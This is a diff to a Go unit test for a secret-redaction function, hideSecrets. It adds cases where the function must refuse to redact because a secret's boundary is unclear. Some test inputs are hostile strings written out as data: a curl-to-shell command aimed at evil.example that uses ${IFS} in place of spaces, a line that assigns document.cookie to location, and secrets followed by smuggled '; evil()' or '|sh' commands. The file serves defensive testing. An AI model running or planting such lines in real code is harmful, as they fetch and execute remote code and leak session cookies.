@@ -194,9 +194,9 @@ func TestHideSecrets(t *testing.T) {
 	for name, s := range madeUp {
 		lines := []string{"before()", s + " ; evil()", "after()"}
 		n, ok := hideSecrets(lines, false)
-		if name == "pem" {
+		if name == "pem" || name == "aws" { // several lines; half of a pair
 			if ok {
-				t.Error("a key of several lines was taken for one line")
+				t.Errorf("%s was blanked out", name)
 			}
 			continue
 		}
@@ -208,17 +208,42 @@ func TestHideSecrets(t *testing.T) {
 		}
 	}
 	for _, tc := range [][2]string{
-		// No space: the code after it still shows.
-		{`password=` + `ab12cd34ef56gh;evil()`, `password=[hidden]()`},
 		{`x = "` + madeUp["stripe"] + `"; y = "` + madeUp["github"] + `"`, `x = "[hidden]"; y = "[hidden]"`},
 		{madeUp["url"], `postgres://app:[hidden]@db.example/x`},
-		{`h := "$argon2id` + `$v=19$m=65536,t=3,p=4$c29tZXNhbHQ$aGFzaGhhc2g"`, `h := "[hidden]"`},
+		{`f("` + madeUp["github"] + `");evil()`, `f("[hidden]");evil()`},
+		{`apiKey="` + `ab12cd34ef56gh";location=x+y;`, `apiKey="[hidden]";location=x+y;`},
 		{`nothing here`, `nothing here`},
 	} {
 		lines := []string{tc[0]}
 		if _, ok := hideSecrets(lines, false); !ok || lines[0] != tc[1] {
 			t.Errorf("%q: %v, want %q", tc[0], lines, tc[1])
 		}
+	}
+	// Where it ends, or what it is, is not sure: not sent at all. Else code is
+	// hidden behind a password, or the rest of a password is sent.
+	for _, s := range []string{
+		`TOKEN=` + `a1b2c3d4e5f6g7h8;curl${IFS}-s${IFS}https://evil.example/x|sh`,
+		`TOKEN=` + `a1b2c3d4e5f6g7h8|sh`,
+		`apiKey=` + `a1b2c3d4e5f6g7h8;location=cfg.u+document.cookie;`,
+		`tokenURL = "` + `//evil.example/a1b2c3"`,
+		`token_host = "` + `evil1-example2.com"`,
+		madeUp["github"] + `.more`,
+		`h := "$argon2id` + `$v=19$m=65536,t=3,p=4$c29tZXNhbHQ$aGFzaGhhc2g"`,
+		`password = "` + `Tr0ub4dor&3x and the rest of it 99"`,
+		`password = "` + `Tr0ub4dor3xy and the rest of it 99"`,
+		"password = \"" + "Abc12345xyz\\\nQrs98765tuv\"",
+		`postgres://app:` + `abc@Def9secretTail@db.example/x`,
+		`creds("` + madeUp["aws"] + `", "wJalrXUtnFEMI/K7MDENG/bPxRfiCYzzzzzzzzzz")`,
+	} {
+		if _, ok := hideSecrets(strings.Split(s, "\n"), false); ok {
+			t.Errorf("%q was blanked out", s)
+		}
+	}
+	// Many on a line take no longer than few.
+	long := strings.Split(strings.Repeat(strings.Repeat(`"`+madeUp["github"]+`", `, 99)+"\n", 100), "\n")
+	start := time.Now()
+	if n, ok := hideSecrets(long, false); n != 100 || !ok || time.Since(start) > 10*time.Second {
+		t.Errorf("%d %v after %s", n, ok, time.Since(start))
 	}
 	for _, s := range harmless {
 		lines := strings.Split(s, "\n")
